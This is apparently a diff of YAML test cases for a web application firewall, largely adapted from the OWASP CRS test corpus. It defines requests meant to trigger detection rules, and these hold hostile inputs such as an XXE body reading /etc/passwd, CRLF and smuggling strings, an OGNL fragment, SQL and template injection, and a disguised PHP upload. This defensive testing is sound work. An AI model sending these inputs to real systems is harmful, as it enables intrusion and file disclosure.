+  name: crs-920180-3
+  place: raw
+  request:
+    method: POST
+    path: /
+    bare: true
+    no_length: true
+    headers:
+        - "Accept-Language: en-us,en;q=0.5"
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Content-Type: application/x-www-form-urlencoded"
+        - "Host: localhost"
+        - "Keep-Alive: 300"
+        - "Proxy-Connection: keep-alive"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920180-3
+- leaf: http-compliance-post-without-length
+  name: crs-920180-1
+  place: raw
+  request:
+    method: POST
+    path: /
+    bare: true
+    no_length: true
+    headers:
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Content-Type: application/x-www-form-urlencoded"
+        - "Host: localhost"
+        - "User-Agent: OWASP CRS test agent"
+    body: hi=test
+  notes: corpus 920180-1
+- leaf: http-compliance-http-version
+  name: crs-920430-5
+  kind: rejected-before-waf
+  place: raw
+  request:
+    wire: "GET / \r\nAccept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5\r\nHost: localhost\r\nUser-Agent: OWASP CRS test agent\r\nX-Request-Id: {ID}\r\n\r\n"
+  notes: corpus 920430-5, a request line without a version (the corpus sets version to an empty string)
+- leaf: http-compliance-http-version
+  name: crs-920430-8
+  kind: rejected-before-waf
+  place: raw
+  request:
+    version: HTTP/4.0
+    method: GET
+    path: /
+    bare: true
+    headers:
+        - "Accept-Encoding: gzip,deflate"
+        - "Accept-Language: en-us,en;q=0.5"
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Host: localhost"
+        - "Keep-Alive: 300"
+        - "Proxy-Connection: keep-alive"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920430-8
+- leaf: http-compliance-method-override-param
+  name: crs-920650-2
+  place: raw
+  request:
+    method: POST
+    path: /api/resource?_method=PUT
+    bare: true
+    headers:
+        - "Accept: */*"
+        - "Host: localhost"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920650-2
+- leaf: http-compliance-method-override-param
+  name: crs-920650-16
+  place: raw
+  request:
+    method: POST
+    path: /api/resource?_method=GET
+    bare: true
+    headers:
+        - "Accept: */*"
+        - "Host: localhost"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920650-16
+- leaf: http-compliance-host-header
+  name: crs-920280-1
+  place: raw
+  request:
+    version: HTTP/1.0
+    method: GET
+    path: /
+    bare: true
+    headers:
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920280-1
+- leaf: http-compliance-host-header
+  name: crs-920350-1
+  place: raw
+  request:
+    method: GET
+    path: /
+    bare: true
+    headers:
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Host: 127.0.0.1"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920350-1
+- leaf: http-compliance-accept-header
+  name: crs-920600-1
+  place: raw
+  request:
+    method: GET
+    path: "/"
+    bare: true
+    headers:
+        - "Accept: text/html;q=0.9;charset=CP1026,*/*;q=0.8"
+        - "Host: localhost"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920600-1
+- leaf: http-compliance-accept-header
+  name: crs-920310-1
+  place: raw
+  request:
+    method: GET
+    path: /
+    bare: true
+    headers:
+        - "Accept: "
+        - "Host: localhost"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920310-1
+- leaf: http-compliance-user-agent-header
+  name: crs-920320-1
+  place: raw
+  request:
+    method: GET
+    path: /
+    bare: true
+    headers:
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Host: localhost"
+  notes: corpus 920320-1
+- leaf: http-compliance-user-agent-header
+  name: crs-920330-1
+  place: raw
+  request:
+    method: GET
+    path: /
+    bare: true
+    headers:
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Host: localhost"
+        - "User-Agent: "
+  notes: corpus 920330-1
+- leaf: http-compliance-content-type-header
+  name: crs-920470-1
+  place: raw
+  request:
+    method: GET
+    path: /
+    bare: true
+    headers:
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Content-Length: 0"
+        - "Content-Type: %{(#nike='multipart/form-data').(#dm=@ognl"
+        - "Host: localhost"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920470-1
+- leaf: http-compliance-content-type-header
+  name: crs-920480-7
+  place: raw
+  request:
+    method: POST
+    path: /
+    bare: true
+    headers:
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Content-Type: application/x-www-form-urlencoded; charset=garbage"
+        - "Host: localhost"
+        - "User-Agent: OWASP CRS test agent"
+    body: test=value
+  notes: corpus 920480-7
+- leaf: http-compliance-accept-encoding
+  name: crs-920520-7
+  place: raw
+  request:
+    method: GET
+    path: /
+    bare: true
+    headers:
+        - "Accept-Encoding: AAAAAAAAAAAAAAAAAAAAAAAA,AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA&AA&**AAAAAAAAAAAAAAAAAAAA**A,AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA,AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA,AAAAAAAAAAAAAAAAAAAAAAAAAAA,****************************AAAAAA, *, ,"
+        - "Accept: */*"
+        - "Host: localhost"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920520-7
+- leaf: http-compliance-restricted-headers
+  name: crs-920450-1
+  place: raw
+  request:
+    method: GET
+    path: /
+    bare: true
+    headers:
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Content-range: test"
+        - "Host: localhost"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920450-1
+- leaf: http-compliance-restricted-headers
+  name: crs-920450-3
+  place: raw
+  request:
+    method: GET
+    path: "/"
+    bare: true
+    headers:
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Host: localhost"
+        - "User-Agent: OWASP CRS test agent"
+        - "lock-token: test"
+  notes: corpus 920450-3
+- leaf: http-compliance-range-header
+  name: crs-920190-2
+  place: raw
+  request:
+    method: GET
+    path: /
+    bare: true
+    headers:
+        - "Accept-Language: en-us,en;q=0.5"
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Connection: close"
+        - "Host: localhost"
+        - "Keep-Alive: 300"
+        - "Proxy-Connection: keep-alive"
+        - "Range: bytes=0-,5-0,5-1,5-2,5-3,5-4,5-5,5-6,5-7,5-8,5-9,5-10,5-11,5-12,5-13,5-14,5-15"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920190-2
+- leaf: http-compliance-range-header
+  name: crs-920660-1
+  place: raw
+  request:
+    method: GET
+    path: "/document.pdf"
+    bare: true
+    headers:
+        - "Accept: */*"
+        - "Host: localhost"
+        - "Request-Range: bytes=0-1023"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920660-1
+- leaf: http-compliance-connection-header
+  name: crs-920210-2
+  place: raw
+  request:
+    method: GET
+    path: /
+    bare: true
+    headers:
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Connection: keep-alive,keep-alive"
+        - "Host: localhost"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920210-2
+- leaf: http-compliance-connection-header
+  name: crs-920210-3
+  place: raw
+  request:
+    method: GET
+    path: /
+    bare: true
+    headers:
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Connection: keep-alive,close"
+        - "Host: localhost"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920210-3
+- leaf: http-compliance-double-url-encoding
+  name: crs-920230-1
+  place: raw
+  request:
+    method: GET
+    path: /?parm=%25%37%33%25%36%46%25%36%44%25%36%35%25%37%34%25%36%35%25%37%38%25%37%34%25%35%46%25%33%31%25%33%32%25%33%33%25%33%34
+    bare: true
+    headers:
+        - "Accept-Language: en-us,en;q=0.5"
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Host: localhost"
+        - "Keep-Alive: 300"
+        - "Proxy-Connection: keep-alive"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920230-1
+- leaf: http-compliance-utf8-tricks
+  name: crs-920250-2
+  place: raw
+  request:
+    method: GET
+    path: /?param=%c0
+    bare: true
+    headers:
+        - "Accept-Language: en-us,en;q=0.5"
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Host: localhost"
+        - "Keep-Alive: 300"
+        - "Proxy-Connection: keep-alive"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920250-2
+- leaf: http-compliance-utf8-tricks
+  name: crs-920540-1
+  place: raw
+  request:
+    method: POST
+    path: /
+    bare: true
+    headers:
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Content-Type: application/x-www-form-urlencoded; charset=utf-8"
+        - "Host: localhost"
+        - "User-Agent: OWASP CRS test agent"
+    body: "testarg=%5Cu0061lert"
+  notes: corpus 920540-1
+- leaf: http-compliance-null-bytes
+  name: crs-920270-5
+  place: raw
+  request:
+    method: GET
+    path: /?test=test1
+    bare: true
+    headers:
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Host: localhost"
+        - "Referer: anything%00"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920270-5
+- leaf: http-compliance-non-printable-characters
+  name: crs-920271-2
+  place: raw
+  request:
+    method: GET
+    path: "/?test=test1%03"
+    bare: true
+    headers:
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Host: localhost"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920271-2
+- leaf: http-compliance-non-printable-characters
+  name: crs-920271-4
+  place: raw
+  request:
+    method: GET
+    path: /?test=test1
+    bare: true
+    headers:
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Cookie: hi%13=bye"
+        - "Host: localhost"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920271-4
+- leaf: http-compliance-allowed-content-types
+  name: crs-920420-18
+  place: raw
+  request:
+    method: POST
+    path: /
+    bare: true
+    headers:
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Content-Type: multipart/related"
+        - "Host: localhost"
+        - "User-Agent: OWASP CRS test agent"
+    body: foo
+  notes: corpus 920420-18
+- leaf: http-compliance-allowed-content-types
+  name: crs-920420-2
+  place: raw
+  request:
+    method: POST
+    path: /
+    bare: true
+    headers:
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Content-Type: my-new-content-type"
+        - "Host: localhost"
+        - "User-Agent: OWASP CRS test agent"
+    body: test
+  notes: corpus 920420-2
+- leaf: http-compliance-blocked-extensions
+  name: crs-920440-2
+  place: raw
+  request:
+    method: GET
+    path: /get/foo.db
+    bare: true
+    headers:
+        - "Accept-Encoding: gzip,deflate"
+        - "Accept-Language: en-us,en;q=0.5"
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Host: localhost"
+        - "Keep-Alive: 300"
+        - "Proxy-Connection: keep-alive"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920440-2
+- leaf: http-compliance-backup-file-probes
+  name: crs-920500-1
+  place: raw
+  request:
+    method: GET
+    path: /index.php~
+    bare: true
+    headers:
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Host: localhost"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920500-1
+- leaf: http-attacks-request-smuggling
+  name: crs-921110-1
+  place: form
+  param: var
+  payload: "\nPOST / HTTP/1.1"
+  notes: corpus 921110-1
+- leaf: http-attacks-response-splitting
+  name: crs-921130-3
+  place: query
+  param: arg1
+  payload: "GET http://www.foo.bar HTTP/1.2"
+  notes: corpus 921130-3
+- leaf: http-attacks-response-splitting
+  name: crs-921120-4
+  place: raw
+  request:
+    method: POST
+    path: /post
+    headers:
+        - "Content-Type: application/x-www-form-urlencoded"
+        - "Referer: http"
+    body: "var=%0d%0aContent-Length: 0"
+  notes: corpus 921120-4
+- leaf: http-attacks-header-crlf-injection
+  name: crs-921151-1
+  place: query
+  param: 941151-1
+  payload: "test\rnext=more"
+  notes: corpus 921151-1
+- leaf: http-attacks-header-crlf-injection
+  name: crs-921160-6
+  place: query
+  param: foo
+  payload: "\r\nrefresh: www.bar.com"
+  notes: corpus 921160-6
+- leaf: http-attacks-duplicate-parameters
+  name: crs-921180-6
+  place: raw
+  request:
+    method: GET
+    path: "/?pineapple=pizza&pineapple=aint-pizza&pineapple=is-pizza&pineapple=aint-pizza2"
+    bare: true
+    headers:
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Host: localhost"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 921180-6
+- leaf: http-attacks-duplicate-parameters
+  name: crs-921180-4
+  place: raw
+  request:
+    method: GET
+    path: /?pineapple=pizza&pineapple=aint-pizza
+  notes: corpus 921180-4
+- leaf: http-attacks-range-dos
+  name: crs-921230-1
+  place: header
+  header: Range
+  payload: 1-2
+  notes: corpus 921230-1
+- leaf: http-attacks-apache-mod-proxy
+  name: crs-921240-1
+  place: raw
+  request:
+    method: GET
+    path: /?unix:AAAAAAAAA|http://coreruleset.org/
+  notes: corpus 921240-1
+- leaf: http-attacks-rfc2109-cookies
+  name: crs-921250-1
+  place: raw
+  request:
+    method: GET
+    path: /
+    headers:
+        - "Cookie: $Version=1; session=\\\"deadbeef; PHPSESSID=secret; dummy=qaz\\\""
+        - "Origin: https://www.example.com"
+        - "Referer: https://www.example.com/"
+  notes: corpus 921250-1
+- leaf: http-attacks-dangerous-content-types
+  name: crs-921421-1
+  place: raw
+  request:
+    method: POST
+    path: /post
+    headers:
+        - "Content-Type: application/x-www-form-urlencoded;boundary=\"application/json\""
+  notes: corpus 921421-1
+- leaf: http-attacks-dangerous-content-types
+  name: crs-921421-2
+  place: raw
+  request:
+    method: POST
+    path: "/post"
+    bare: true
+    headers:
+        - "Content-Type: application/x-www-form-urlencoded;boundary=\"application/vnd.mycompany.myapp.customer-v2+json\""
+        - "Host: localhost"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 921421-2
+- leaf: ldap-injection
+  name: crs-921200-13
+  place: form
+  param: foo
+  payload: "bar)(&)"
+  notes: corpus 921200-13
+- leaf: mail-protocol-injection
+  name: crs-932301-1
+  place: query
+  param: test
+  payload: "\r\nDATA"
+  notes: corpus 932301-1
+- leaf: mail-protocol-injection
+  name: crs-932301-4
+  place: query
+  param: attackme
+  payload: "\r\nQUIT"
+  notes: corpus 932301-4
+- leaf: template-injection
+  name: crs-934180-1
+  place: query
+  param: x
+  payload: "{% if True %}49{% endif %}"
+  notes: corpus 934180-1
+- leaf: data-uri-abuse
+  name: crs-934170-3
+  place: query
+  param: ssrf
+  payload: "data:text/plain"
+  notes: corpus 934170-3
+- leaf: server-data-leakage-aspnet-errors
+  name: crs-950150-1
+  place: response
+  response:
+    body: "ViewStateException: Invalid viewstate detected."
+  notes: corpus 950150-1
+- leaf: server-data-leakage-aspnet-errors
+  name: crs-950150-4
+  place: response
+  response:
+    body: "HttpParseException: Error parsing the HTTP request."
+  notes: corpus 950150-4
+- leaf: server-data-leakage-5xx-bodies
+  name: crs-950100-1
+  place: response
+  response:
+    status: 500
+  notes: corpus 950100-1
+- leaf: server-data-leakage-5xx-bodies
+  name: crs-950020-2
+  place: response
+  response:
+    status: 500
+    headers:
+        Content-Encoding: gzip
+  notes: corpus 950020-2
+- leaf: web-shell-detection
+  name: crs-955100-1
+  place: response
+  response:
+    body: "<h1>.:NCC:. Shell v"
+  notes: corpus 955100-1
+- leaf: web-shell-detection
+  name: crs-955400-3
+  place: response
+  response:
+    body: "<html><head><title>RHTOOLS"
+  notes: corpus 955400-3
+- leaf: scanner-detection-user-agent
+  name: crs-913100-1
+  place: raw
+  request:
+    method: GET
+    path: /get
+    bare: true
+    headers:
+        - "Accept-Encoding: gzip,deflate"
+        - "Accept-Language: en-us,en;q=0.5"
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Host: localhost"
+        - "Keep-Alive: 300"
+        - "Proxy-Connection: keep-alive"
+        - "User-Agent: Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 5.1; SV1; .NET CLR 2.0.50727) Havij"
+  notes: corpus 913100-1
+- leaf: session-fixation-cookie-injection
+  name: crs-943100-2
+  place: raw
+  request:
+    method: GET
+    path: /get/foo.php?test=.cookie;expires=
+    headers:
+        - "Referer: http"
+  notes: corpus 943100-2
+- leaf: session-fixation-external-referer
+  name: crs-943110-36
+  place: raw
+  request:
+    method: GET
+    path: /app.cfm?cfsid=12345
+    headers:
+        - "Referer: https://badactor.org/"
+  notes: corpus 943110-36
+- leaf: session-fixation-missing-referer
+  name: crs-943120-1
+  place: query
+  param: jsessionid
+  payload: 74B0CB414BD77D17B5680A6386EF1666
+  notes: corpus 943120-1
+- leaf: request-validation-argument-limits
+  name: crs-920360-1
+  place: raw
+  request:
+    method: GET
+    path: /?11111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111=foo
+    bare: true
+    headers:
+        - "Accept-Encoding: gzip,deflate"
+        - "Accept-Language: en-us,en;q=0.5"
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Host: localhost"
+        - "Keep-Alive: 300"
+        - "Proxy-Connection: keep-alive"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920360-1
+- leaf: request-validation-argument-limits
+  name: crs-920370-1
+  place: raw
+  request:
+    method: GET
+    path: /?foo=11111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111111
+    bare: true
+    headers:
+        - "Accept-Encoding: gzip,deflate"
+        - "Accept-Language: en-us,en;q=0.5"
+        - "Accept: text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+        - "Host: localhost"
+        - "Keep-Alive: 300"
+        - "Proxy-Connection: keep-alive"
+        - "User-Agent: OWASP CRS test agent"
+  notes: corpus 920370-1
+# ---- Native leaves and CRS leaves the corpus has no request for. The
+# ---- shape of each row follows the leaf's catalog text or the rule's own
+# ---- pattern (noted per row). Limits are the defaults.
+- leaf: request-validation-max-body-size
+  name: body-over-10mb
+  place: raw
+  request:
+    method: POST
+    path: /upload
+    headers: ["Content-Type: application/octet-stream"]
+    body_repeat: "A*10485761"
+  notes: default max_body_size is 10MB; one byte over
+- leaf: request-validation-max-url-length
+  name: url-over-8192
+  place: raw
+  request:
+    path: /
+    path_fill: 8200
+  notes: default max_url_length is 8192
+- leaf: request-validation-max-header-size
+  name: headers-over-16kb
+  place: raw
+  request:
+    path: /
+    header_pad: 17000
+  notes: default max_header_size is 16KB
+- leaf: request-validation-max-header-count
+  name: 120-headers
+  place: raw
+  request:
+    path: /
+    header_fill: 120
+  notes: default max_header_count is 100
+- leaf: request-validation-allowed-methods
+  name: trace-method
+  place: raw
+  request:
+    method: TRACE
+    path: /
+  notes: TRACE is not in the default method list
+- leaf: request-validation-allowed-methods
+  name: made-up-method
+  place: raw
+  request:
+    method: BREW
+    path: /
+  notes: not a method at all
+- leaf: request-validation-require-host-header
+  name: empty-host
+  kind: rejected-before-waf
+  place: raw
+  request:
+    path: /
+    headers: ["Host: "]
+  notes: existing scenario shape (request-limits/04)
+- leaf: request-validation-require-host-header
+  name: http10-no-host
+  place: raw
+  request:
+    version: HTTP/1.0
+    path: /
+    bare: true
+  notes: HTTP/1.0 may omit Host, so the request reaches the WAF; HTTP/1.1 without Host is refused by the server layer
+- leaf: request-validation-require-content-type
+  name: post-body-no-content-type
+  place: raw
+  request:
+    method: POST
+    path: /data
+    body: some body content
+  notes: existing scenario shape (request-content-type-required/01)
+- leaf: json-parsing-max-depth
+  name: depth-25
+  place: raw
+  request:
+    method: POST
+    path: /api/data
+    headers: ["Content-Type: application/json"]
+    body: '{{ "[" | repeat 25 }}{{ "]" | repeat 25 }}'
+  notes: default json_depth is 20
+- leaf: json-parsing-max-keys
+  name: 1001-keys
+  place: raw
+  request:
+    method: POST
+    path: /api/data
+    headers: ["Content-Type: application/json"]
+    gen: "json-keys:1001"
+  notes: default json_keys is 1000
+- leaf: xml-parsing-max-depth
+  name: depth-25
+  place: raw
+  request:
+    method: POST
+    path: /api/data
+    headers: ["Content-Type: application/xml"]
+    body: '{{ "<a>" | repeat 25 }}deep{{ "</a>" | repeat 25 }}'
+  notes: default xml_depth is 20
+- leaf: xml-parsing-external-entities
+  name: xxe-file
+  place: raw
+  request:
+    method: POST
+    path: /api/data
+    headers: ["Content-Type: application/xml"]
+    body: |
+      <?xml version="1.0"?>
+      <!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]>
+      <foo>&xxe;</foo>
+  notes: existing scenario shape (body-parsing/08)
+- leaf: xml-parsing-entity-expansion
+  name: 101-references
+  place: raw
+  request:
+    method: POST
+    path: /api/data
+    headers: ["Content-Type: application/xml"]
+    body: |
+      <?xml version="1.0"?>
+      <!DOCTYPE bomb [ <!ENTITY x "data"> ]>
+      <root>{{ "&x;" | repeat 101 }}</root>
+  notes: default xml_entities is 100; one internal entity, no external one
+- leaf: resource-limits-max-inspection-size
+  name: form-body-140kb
+  place: raw
+  request:
+    method: POST
+    path: /submit
+    headers: ["Content-Type: application/x-www-form-urlencoded"]
+    body: "a="
+    body_repeat: "x*140000"
+  notes: default max_inspect_size is 128KB
+- leaf: resource-limits-decompression-ratio
+  name: gzip-zeros-1mb
+  place: raw
+  request:
+    method: POST
+    path: /api/data
+    headers: ["Content-Type: application/octet-stream", "Content-Encoding: gzip"]
+    gzip: "0*1000000"
+  notes: ratio about 1000, default limit is 100
+- leaf: openapi-path-not-in-spec
+  name: unknown-path
+  place: raw
+  profile: openapi
+  request:
+    path: /nonexistent
+  notes: existing scenario shape (openapi-invalid-path)
+- leaf: openapi-method-not-in-spec
+  name: delete-users
+  place: raw
+  profile: openapi
+  request:
+    method: DELETE
+    path: /users
+  notes: existing scenario shape (openapi-invalid-method)
+- leaf: openapi-parameter-mismatch
+  name: id-not-integer
+  place: raw
+  profile: openapi
+  request:
+    path: /users/not-an-integer
+  notes: existing scenario shape (openapi-invalid-params)
+- leaf: openapi-body-mismatch
+  name: age-not-integer
+  place: raw
+  profile: openapi
+  request:
+    method: POST
+    path: /users
+    headers: ["Content-Type: application/json"]
+    body: '{"age": "not-a-number"}'
+  notes: required name missing and age has the wrong type
+- leaf: openapi-content-type-not-in-spec
+  name: xml-body
+  place: raw
+  profile: openapi
+  request:
+    method: POST
+    path: /users
+    headers: ["Content-Type: application/xml"]
+    body: "<user><name>x</name></user>"
+  notes: the spec accepts JSON only; the route accepts XML
+- leaf: file-upload-limits-max-file-count
+  name: three-files
+  place: raw
+  profile: strict
+  request:
+    method: POST
+    path: /upload
+    headers: ["Content-Type: multipart/form-data; boundary=mxb"]
+    body: |
+      --mxb
+      Content-Disposition: form-data; name="f1"; filename="a.png"
+      Content-Type: image/png
+
+      valid image content here
+      --mxb
+      Content-Disposition: form-data; name="f2"; filename="b.png"
+      Content-Type: image/png
+
+      valid image content here
+      --mxb
+      Content-Disposition: form-data; name="f3"; filename="c.png"
+      Content-Type: image/png
+
+      valid image content here
+      --mxb--
+  notes: the strict profile allows 2 files
+- leaf: file-upload-limits-max-file-size
+  name: file-over-1kb
+  place: raw
+  profile: strict
+  request:
+    method: POST
+    path: /upload
+    headers: ["Content-Type: multipart/form-data; boundary=mxb"]
+    body: |
+      --mxb
+      Content-Disposition: form-data; name="f"; filename="a.png"
+      Content-Type: image/png
+
+      {{ "1" | repeat 2048 }}
+      --mxb--
+  notes: the strict profile allows 1KB per file
+- leaf: file-upload-limits-allowed-types
+  name: text-plain-file
+  place: raw
+  profile: strict
+  request:
+    method: POST
+    path: /upload
+    headers: ["Content-Type: multipart/form-data; boundary=mxb"]
+    body: |
+      --mxb
+      Content-Disposition: form-data; name="f"; filename="notes.txt"
+      Content-Type: text/plain
+
+      plain text content
+      --mxb--
+  notes: the strict profile allows image/png and image/jpeg
+- leaf: file-upload-limits-double-extension
+  name: shell-php-jpg
+  place: raw
+  profile: strict
+  request:
+    method: POST
+    path: /upload
+    headers: ["Content-Type: multipart/form-data; boundary=mxb"]
+    body: |
+      --mxb
+      Content-Disposition: form-data; name="f"; filename="shell.php.jpg"
+      Content-Type: image/jpeg
+
+      FAKEJPG
+      --mxb--
+  notes: existing scenario shape (multipart-uploads/04)
+- leaf: file-upload-attacks-header-tricks
+  name: part-header-space-before-colon
+  place: raw
+  request:
+    method: POST
+    path: /upload
+    headers: ["Content-Type: multipart/form-data; boundary=mxb"]
+    body: "--mxb\nContent-Disposition: form-data; name=\"a\"\nEvil : 1\n\nv\n--mxb--\n"
+  notes: rule 922130 pattern, a part header name with a space before the colon; a control character in the name is refused by the body parser first
+- leaf: php-php2shell-session-upload-progress
+  name: upload-progress-field
+  place: multipart
+  param: PHP_SESSION_UPLOAD_PROGRESS
+  payload: "123"
+  notes: existing scenario shape (blocking-php2shell/01)
+- leaf: php-php2shell-part-headers
+  name: 4001-part-headers
+  place: raw
+  request:
+    method: POST
+    path: /upload
+    headers: ["Content-Type: multipart/form-data; boundary=mxb"]
+    body: |
+      --mxb
+      Content-Disposition: form-data; name="x"
+      {{ "X-P: a
+      " | repeat 4000 }}
+      v
+      --mxb--
+  notes: existing scenario shape (blocking-php2shell-multipart/01), over the 4000-line cap
+- leaf: php-php2shell-empty-file-controls
+  name: 21-empty-file-controls
+  place: raw
+  request:
+    method: POST
+    path: /upload
+    headers: ["Content-Type: multipart/form-data; boundary=mxb"]
+    body: |
+      --mxb
+      Content-Disposition: form-data; name="title"
+
+      hello
+      {{ '--mxb
+      Content-Disposition: form-data; name="doc[a][b]"; filename=""
+      Content-Type: application/octet-stream
+
+
+      ' | repeat 21 }}--mxb--
+  notes: existing scenario shape (blocking-php2shell-multipart/02), 21 empty file controls
+- leaf: cross-site-scripting-function-call-evasion
+  name: alert-call
+  place: query
+  param: q
+  payload: alert.call(null,1)
+  notes: shape from the unit tests of rule 210001
+- leaf: cross-site-scripting-function-call-evasion
+  name: grouped-call
+  place: query
+  param: q
+  payload: (alert)(1)
+  notes: shape from the unit tests of rule 210002
+- leaf: http-compliance-malformed-body
+  name: truncated-json
+  place: raw
+  request:
+    method: POST
+    path: /api/data
+    headers: ["Content-Type: application/json"]
+    body: '{"user": "x", "bio": "hello"'
+  notes: existing scenario shape (body-parsing/06)
+- leaf: http-compliance-malformed-body
+  name: mismatched-xml
+  place: raw
+  request:
+    method: POST
+    path: /api/data
+    headers: ["Content-Type: application/xml"]
+    body: "<a><b>text</a></b>"
+  notes: existing scenario shape (body-parsing/07)
+- leaf: http-compliance-content-length
+  name: non-digit-length
+  kind: rejected-before-waf
+  place: raw
+  request:
+    method: POST
+    path: /submit
+    headers: ["Content-Type: application/x-www-form-urlencoded", "Content-Length: abc"]
+  notes: rule 920160 matches a Content-Length that is not all digits
+- leaf: http-compliance-conflicting-length
+  name: length-and-chunked
+  place: raw
+  request:
+    method: POST
+    path: /submit
+    headers: ["Content-Type: application/x-www-form-urlencoded", "Content-Length: 5", "Transfer-Encoding: chunked"]
+    body: "0\r\n\r\n"
+  notes: rule 920181, both headers present (RFC 9112 forbids it)
+- leaf: http-compliance-uri-fragments
+  name: fragment-in-path
+  place: raw
+  request:
+    path: /index.html#frag
+  notes: rule 920610, raw # in the request target
+- leaf: base64-decoding-path
+  name: sqli-in-segment
+  kind: enables-detection
+  place: path
+  payload: /JyBPUiAxPTEtLQ==/users
+  skip: [base64, base64-filler]
